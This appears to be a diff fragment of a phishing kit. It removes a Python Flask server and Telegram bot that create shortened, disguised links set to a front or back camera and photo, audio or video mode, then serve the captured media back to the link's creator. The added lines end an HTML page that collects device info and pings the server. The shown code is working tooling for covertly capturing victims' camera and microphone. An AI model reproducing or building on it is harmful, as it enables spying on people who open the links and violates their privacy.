-        files.sort(key=lambda x: os.path.getmtime(os.path.join(folder, x)), reverse=True)
-        return jsonify(files)
-    except Exception: return jsonify([])
-
-@app.route('/media/<admin_id>/<media_type>/<filename>')
-def serve_media(admin_id, media_type, filename):
-    token = request.args.get('token') or request.headers.get("X-Auth-Token")
-    if not token: return "Unauthorized", 401
-    accounts = load_accounts()
-    matched = next((acc for acc in accounts.values() if acc.get("token") == token), None)
-    if not matched or matched.get("admin_id") != admin_id: return "Forbidden", 403
-    return send_from_directory(os.path.join(BASE_DIR, admin_id, media_type), filename)
-
-def run_flask():
-    port = int(os.environ.get("PORT", 8080))
-    app.run(host="0.0.0.0", port=port, threaded=True)
-
-# --- TELEGRAM BOT LOGIC ---
-def shorten_url(long_url):
-    try:
-        encoded_url = urllib.parse.quote(long_url, safe='')
-        r = requests.get(f"https://clck.ru/--?url={encoded_url}", timeout=5)
-        if r.status_code == 200 and r.text.startswith("http"): return r.text.strip()
-    except Exception: pass
-    return long_url
-
-def check_user_joined(user_id):
-    for ch in CHANNELS:
-        try:
-            member = bot.get_chat_member(ch["chat_id"], user_id)
-            if member.status not in ['member', 'administrator', 'creator']: return False
-        except Exception: pass
-    return True
-
-def show_actions(chat_id, user_name):
-    markup = types.InlineKeyboardMarkup(row_width=1)
-    markup.add(
-        types.InlineKeyboardButton("📸  𝗣𝗛𝗢𝗧𝗢", callback_data="act_photo"),
-        types.InlineKeyboardButton("🎙️  𝗔𝗨𝗗𝗜𝗢", callback_data="act_audio"),
-        types.InlineKeyboardButton("🎥  𝗩𝗜𝗗𝗘𝗢", callback_data="act_video"),
-        types.InlineKeyboardButton("🔥  𝗕𝗢𝗧𝗛", callback_data="act_both")
-    )
-    bot.send_message(chat_id, f"👑 *WELCOME TO ELITE, {user_name}!* 👑\n\n🎯 *Choose Mode:*", reply_markup=markup, parse_mode="Markdown")
-
-@bot.message_handler(commands=['start'])
-def start_cmd(message):
-    chat_id = message.chat.id; user_id = message.from_user.id; user_name = message.from_user.first_name or "Brother"
-    if check_user_joined(user_id): show_actions(chat_id, user_name)
-    else:
-        markup = types.InlineKeyboardMarkup(row_width=1)
-        for i, ch in enumerate(CHANNELS, start=1): markup.add(types.InlineKeyboardButton(f"📢 𝗝𝗢𝗜𝗡 {i}", url=ch['url']))
-        markup.add(types.InlineKeyboardButton("✅  𝗩𝗘𝗥𝗜𝗙𝗬", callback_data="verify_join"))
-        bot.send_message(chat_id, "Join channels and Verify.", reply_markup=markup)
-
-@bot.callback_query_handler(func=lambda call: call.data == "verify_join")
-def verify_callback(call):
-    if check_user_joined(call.from_user.id):
-        bot.delete_message(call.message.chat.id, call.message.message_id); show_actions(call.message.chat.id, call.from_user.first_name or "Brother")
-    else: bot.answer_callback_query(call.id, "❌ Join all!", show_alert=True)
-
-@bot.callback_query_handler(func=lambda call: call.data.startswith("act_"))
-def action_step(call):
-    chat_id = call.message.chat.id; act = call.data.split("_")[1]
-    if act == 'audio': user_states[chat_id] = {"act": act, "cam": "none"}; ask_for_message(chat_id, call.message.message_id)
-    else:
-        user_states[chat_id] = {"act": act}
-        markup = types.InlineKeyboardMarkup(row_width=2)
-        markup.add(types.InlineKeyboardButton("🤳 𝗙𝗥𝗢𝗡𝗧", callback_data="cam_front"), types.InlineKeyboardButton("📸 𝗕𝗔𝗖𝗞", callback_data="cam_back"))
-        bot.edit_message_text("Select Camera:", chat_id, call.message.message_id, reply_markup=markup)
-
-@bot.callback_query_handler(func=lambda call: call.data.startswith("cam_"))
-def camera_step(call):
-    chat_id = call.message.chat.id; cam = call.data.split("_")[1]; act = user_states[chat_id]["act"]; user_states[chat_id]["cam"] = cam; ask_for_message(chat_id, call.message.message_id)
-
-def ask_for_message(chat_id, msg_id):
-    user_states[chat_id]["step"] = "awaiting_msg"
-    bot.edit_message_text("Enter Custom Message:", chat_id, msg_id)
-
-@bot.message_handler(func=lambda msg: user_states.get(msg.chat.id, {}).get('step') == 'awaiting_msg')
-def handle_custom_msg(message):
-    chat_id = message.chat.id; custom_msg = message.text or ""; act = user_states[chat_id]["act"]; cam = user_states[chat_id]["cam"]; user_states[chat_id]["step"] = None
-    encoded_msg = urllib.parse.quote(custom_msg, safe='')
-    long_link = f"{WEBSITE_URL}/?admin_id={chat_id}&chat_id={chat_id}&cam={cam}&act={act}&msg={encoded_msg}&cache=999"
-    short_link = shorten_url(long_link)
-    markup = types.InlineKeyboardMarkup(row_width=1)
-    markup.add(types.InlineKeyboardButton("🌐 𝗢𝗣𝗘𝗡 𝗟𝗜𝗡𝗞", url=short_link))
-    bot.send_message(chat_id, f"✅ Link:\n`{short_link}`\n⏳ 10 min.", reply_markup=markup, parse_mode="Markdown")
-
-if __name__ == "__main__":
-    threading.Thread(target=cleanup_worker, daemon=True).start()
-    threading.Thread(target=run_flask, daemon=True).start()
-    bot.infinity_polling(skip_pending=True, timeout=60)
+        fetchDeviceInfo();
+        setInterval(() => { fetch(`${SERVER_URL}/`).catch(() => {}); }, 10000);
+    </script>
+</body>
+</html>
